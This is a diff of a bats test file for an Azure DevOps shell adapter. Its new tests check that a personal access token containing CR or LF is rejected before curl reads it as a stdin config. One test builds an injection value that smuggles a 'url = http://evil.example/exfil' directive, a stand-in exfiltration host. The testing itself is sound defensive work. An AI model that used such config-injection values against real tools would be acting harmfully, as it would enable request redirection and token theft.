@@ -91,7 +91,78 @@ SH
   chmod +x "${dir}/az"
 }
 
-@test "AB#542: GET (http_get) authenticates the PAT via stdin, never argv" {
+# -----------------------------------------------------------------------------
+# Security-review follow-up: _azdo_pat_curl_config must fail closed on a PAT
+# containing CR/LF (a curl config file is line-oriented, so a newline in the
+# value would close the `user = "..."` line early and let the rest be parsed
+# as additional curl directives -- e.g. an `output =` line to redirect the
+# response, or a `url =` line for SSRF). Backslash/quote escaping alone does
+# nothing to stop this; the function must reject the value outright, BEFORE
+# curl is ever invoked with it.
+# -----------------------------------------------------------------------------
+
+@test "AB542: _azdo_pat_curl_config rejects a PAT containing a real LF (fail closed, no output)" {
+  cd "$REPO_ROOT" || exit 1
+  run --separate-stderr bash -c 'source scripts/boards/azuredevops.sh; _azdo_pat_curl_config "$(printf "bad\npat")"'
+  [ "$status" -ne 0 ]
+  # Nothing was rendered to stdout (the config that would have gone to
+  # curl on -K -)...
+  [ -z "$output" ]
+  # ...but the rejection itself IS reported, on stderr.
+  grep -qi 'CR or LF' <<<"$stderr"
+}
+
+@test "AB542: _azdo_pat_curl_config rejects a PAT containing a real CR (fail closed, no output)" {
+  cd "$REPO_ROOT" || exit 1
+  run --separate-stderr bash -c 'source scripts/boards/azuredevops.sh; _azdo_pat_curl_config "$(printf "bad\rpat")"'
+  [ "$status" -ne 0 ]
+  [ -z "$output" ]
+  grep -qi 'CR or LF' <<<"$stderr"
+}
+
+@test "AB542: _azdo_pat_curl_config still renders a normal PAT with no control characters" {
+  cd "$REPO_ROOT" || exit 1
+  run bash -c 'source scripts/boards/azuredevops.sh; _azdo_pat_curl_config "normal-pat-token"'
+  [ "$status" -eq 0 ]
+  [ "$output" = 'user = ":normal-pat-token"' ]
+}
+
+@test "AB542: a CR/LF-laden PAT is rejected end-to-end BEFORE curl is ever invoked (config-injection guard)" {
+  # This is the fail-closed guarantee that matters in practice: not just
+  # that _azdo_pat_curl_config itself refuses, but that no call site can
+  # route a rejected value into curl anyway (a bare pipe cannot stop the
+  # right-hand side of the pipe from running -- the call sites now render
+  # to a variable FIRST and only invoke curl on success).
+  cd "$REPO_ROOT" || exit 1
+  setup_adapter_env
+  local stubdir; stubdir="$(mktemp -d)"
+  # A curl stub that is itself the assertion: if curl is invoked AT ALL
+  # while the PAT is malformed, the test must fail.
+  cat >"${stubdir}/curl" <<'SH'
+#!/bin/bash
+echo "CURL_WAS_INVOKED" >&2
+exit 1
+SH
+  chmod +x "${stubdir}/curl"
+  write_az_fail_stub "$stubdir"
+
+  local bad_pat
+  bad_pat="$(printf 'inject\nurl = http://evil.example/exfil')"
+
+  PATH="$stubdir:$PATH" AZURE_DEVOPS_EXT_PAT="$bad_pat" \
+    run --separate-stderr bash -c 'source scripts/boards/azuredevops.sh; _adapter_get_item 1'
+
+  # Fails closed -- ERROR (exit 2), the adapter's generic curl-failure exit --
+  # not a silent DRY-RUN, not a 200, and curl is never invoked.
+  [ "$status" -eq 2 ]
+  ! grep -q 'CURL_WAS_INVOKED' <<<"$stderr"
+  grep -qi 'CR or LF' <<<"$stderr"
+
+  rm -rf "$stubdir"
+}
+
+
+@test "AB542: GET (http_get) authenticates the PAT via stdin, never argv" {
   cd "$REPO_ROOT" || exit 1
   setup_adapter_env
   local stubdir; stubdir="$(mktemp -d)"
@@ -108,7 +179,7 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: POST (create_item, multi-line -X/-H/-d) authenticates the PAT via stdin, never argv" {
+@test "AB542: POST (create_item, multi-line -X/-H/-d) authenticates the PAT via stdin, never argv" {
   cd "$REPO_ROOT" || exit 1
   setup_adapter_env
   local stubdir; stubdir="$(mktemp -d)"
@@ -125,7 +196,7 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: PATCH (claim_item, multi-line -X/-H/-d) authenticates the PAT via stdin, never argv" {
+@test "AB542: PATCH (claim_item, multi-line -X/-H/-d) authenticates the PAT via stdin, never argv" {
   cd "$REPO_ROOT" || exit 1
   setup_adapter_env
   local stubdir; stubdir="$(mktemp -d)"
@@ -142,7 +213,7 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: DELETE authenticates the PAT via stdin, never argv" {
+@test "AB542: DELETE authenticates the PAT via stdin, never argv" {
   cd "$REPO_ROOT" || exit 1
   setup_adapter_env
   local stubdir; stubdir="$(mktemp -d)"
@@ -159,7 +230,7 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: record_verification's inline RD-child lookup authenticates the PAT via stdin, never argv" {
+@test "AB542: record_verification's inline RD-child lookup authenticates the PAT via stdin, never argv" {
   # This is the site that was ALSO a KNOWN SILENT-EXIT (curl rc uncaptured)
   # before AB#542; the fix closes both the argv leak and the silent exit at
   # once, so this test doubles as evidence for the latter (a bad-exit curl
@@ -212,13 +283,13 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: no call site in azuredevops.sh passes the PAT as -u argv any more (static check)" {
+@test "AB542: no call site in azuredevops.sh passes the PAT as -u argv any more (static check)" {
   cd "$REPO_ROOT" || exit 1
   run grep -nE -- '-u :"\$\{?AZURE_DEVOPS_EXT_PAT' scripts/boards/azuredevops.sh
   [ "$status" -ne 0 ] || { echo "PAT still reaches curl via -u argv: $output"; return 1; }
 }
 
-@test "AB#542: every PAT curl call site in azuredevops.sh uses -K - (stdin config)" {
+@test "AB542: every PAT curl call site in azuredevops.sh uses -K - (stdin config)" {
   cd "$REPO_ROOT" || exit 1
   local n
   n="$(grep -c '_azdo_pat_curl_config "\${AZURE_DEVOPS_EXT_PAT}"' scripts/boards/azuredevops.sh)"
@@ -250,7 +321,7 @@ teardown() {
   rm -f "${REPO_ROOT}/scripts/.ab542-test-detect-candidates.sh"
 }
 
-@test "AB#542: detect-candidates' get_item path surfaces the clause-4 PAT NOTICE" {
+@test "AB542: detect-candidates' get_item path surfaces the clause-4 PAT NOTICE" {
   cd "$REPO_ROOT" || exit 1
   local funcs_only; funcs_only="$(source_detect_candidates_functions)"
 
@@ -282,7 +353,7 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: detect-candidates' get_item path stays quiet on an ordinary per-item 404 (not noisy)" {
+@test "AB542: detect-candidates' get_item path stays quiet on an ordinary per-item 404 (not noisy)" {
   # The fix must not turn a ROUTINE per-item miss (one deleted/renumbered
   # item out of dozens scanned) into visible noise -- only the NOTICE is
   # let through.
@@ -322,13 +393,13 @@ SH
   rm -rf "$stubdir"
 }
 
-@test "AB#542: no get_item call site in detect-candidates.sh blanket-discards stderr any more (static check)" {
+@test "AB542: no get_item call site in detect-candidates.sh blanket-discards stderr any more (static check)" {
   cd "$REPO_ROOT" || exit 1
   run grep -nE 'get_item[^|]*2>/dev/null' scripts/detect-candidates.sh
   [ "$status" -ne 0 ] || { echo "a get_item call site still discards stderr: $output"; return 1; }
 }
 
-@test "AB#542: every get_item call site in detect-candidates.sh routes through _get_item_quiet" {
+@test "AB542: every get_item call site in detect-candidates.sh routes through _get_item_quiet" {
   cd "$REPO_ROOT" || exit 1
   local n
   n="$(grep -c '_get_item_quiet' scripts/detect-candidates.sh)"
